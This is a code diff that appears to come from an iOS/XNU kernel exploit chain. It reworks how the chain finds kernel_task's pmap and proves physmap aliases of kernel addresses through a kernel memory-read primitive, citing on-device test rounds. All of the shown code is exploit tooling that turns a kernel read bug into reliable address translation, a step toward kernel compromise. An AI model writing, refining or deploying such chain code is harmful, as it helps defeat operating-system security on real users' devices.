@@ -368,7 +368,8 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
 typedef struct ds_pmap_candidate {
     uint64_t pmap;
     uint64_t root_va;
-    uint64_t bias;
+    uint64_t bias;               // the WALK bias (aperture constant) the proof used
+    const ds_geometry *geometry; // the geometry whose full alias proof passed
 } ds_pmap_candidate;
 
 /// Test a pmap candidate: run the FULL alias proof of `probe_va` (a kernel address)
@@ -379,9 +380,18 @@ typedef struct ds_pmap_candidate {
 /// Round 60: `allow_image_root` comes from the kernel-VM map match and reaches the
 /// alias walk through ds_physmap.allow_image_root — the static kernel_pmap root IS
 /// an in-image object (device: tte = kernel_base + 0x1D28000, a live 16K root page).
-static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bias,
-                                uint64_t probe_va, bool allow_image_root,
-                                ds_pmap_candidate *out) {
+///
+/// Round 62, device-proven (round-61 log, rc=-106 run: the kernel root passed
+/// pair_ok with its own bias and BOTH geometries failed with "no alias"): the
+/// pair's bias is the IMAGE's VA<->PA offset (iBoot load placement) — it translates
+/// only image-resident PAs. Every dependent L2/L3 table read and the alias itself
+/// must use the APERTURE constant (the self pmap's bias): pa + self_bias is mapped
+/// for EVERY DRAM-window PA, so the walk lands in mapped memory by construction,
+/// never in the image or the unmapped static gap. `walk_bias` is that aperture
+/// constant; `pair_bias` stays a structural coherence check inside pair_ok only.
+static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t pair_bias,
+                                uint64_t walk_bias, uint64_t probe_va,
+                                bool allow_image_root, ds_pmap_candidate *out) {
     uint64_t root_va = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     if (!ds_kernel_va(root_va)) { return false; }
     // Round 58: pair_ok refuses an image-internal root first; this is defense in
@@ -391,15 +401,23 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bi
 
     const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
     const ds_geometry *geometry = NULL;
-    if (!ds_physmap_proven_word_multi(candidates, 2, root_va, bias, probe_va,
-                                      ds_kread64, allow_image_root, &geometry)) { return false; }
+    if (!ds_physmap_proven_word_multi(candidates, 2, root_va, walk_bias, probe_va,
+                                      ds_kread64, allow_image_root, &geometry)) {
+        DS_LOG("chain: KERNEL pmap %#llx (root %#llx) accepted structurally "
+               "(pair bias %#llx) — alias proof failed with aperture bias %#llx",
+               (unsigned long long)pmap, (unsigned long long)root_va,
+               (unsigned long long)pair_bias, (unsigned long long)walk_bias);
+        return false;
+    }
 
     out->pmap = pmap;
     out->root_va = root_va;
-    out->bias = bias;
-    DS_LOG("chain: KERNEL pmap accepted (%s): root %#llx translates %#llx",
+    out->bias = walk_bias;
+    out->geometry = geometry;
+    DS_LOG("chain: KERNEL pmap accepted (%s): root %#llx translates %#llx "
+           "with the aperture bias %#llx",
            geometry->name, (unsigned long long)root_va,
-           (unsigned long long)probe_va);
+           (unsigned long long)probe_va, (unsigned long long)walk_bias);
     return true;
 }
 
@@ -454,7 +472,7 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base,
                        (unsigned long long)pmap, why);
                 continue;
             }
-            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va,
+            if (ds_test_kernel_pmap(pmap, kernel_base, bias, expected_bias, probe_va,
                                     trusted_image_pmap, out)) { return true; }
         }
     }
@@ -531,10 +549,11 @@ int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_res
 
     // Kernel pmap: user roots do NOT cover the kernel region (round 49), so the
     // aperture root must come from kernel_task. Probe with proc_ro when split (or
-    // kernel_base when pre-split — any kernel address works). Round 59: pass the
-    // self pmap's measured bias — the kernel root must translate with the SAME
-    // aperture constant, and kernel_map+0x40 (the static kernel_pmap) becomes the
-    // one allowed image-resident candidate.
+    // kernel_base when pre-split — any kernel address works). Round 59/62: the self
+    // pmap's measured bias is BOTH the pair-coherence reference and the WALK bias —
+    // the aperture constant translates every DRAM-window PA, while the kernel pair's
+    // own bias describes only the image-resident root itself. kernel_map+0x40 (the
+    // static kernel_pmap) stays the one allowed image-resident candidate.
     const uint64_t probe_va = (proc_ro != 0) ? proc_ro : kernel_base;
     ds_pmap_candidate kernel_pmap = {0};
     if (!ds_find_kernel_pmap(task, kernel_base, bias, probe_va, &kernel_pmap)) {
@@ -542,8 +561,10 @@ int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_res
     }
     out->kernel_pmap = kernel_pmap.pmap;
     out->kernel_pmap_root = kernel_pmap.root_va;
-    out->bias = kernel_pmap.bias;   // the kernel pmap's own (tte, ttep) pair
+    out->bias = kernel_pmap.bias;   // the APERTURE bias the proof walked with
+    if (kernel_pmap.geometry) {
+        snprintf(out->geometry, sizeof(out->geometry), "%s", kernel_pmap.geometry->name);
+    }
 
-    snprintf(out->geometry, sizeof(out->geometry), "%s", branch->name);
     return DS_RC_OK;
 }
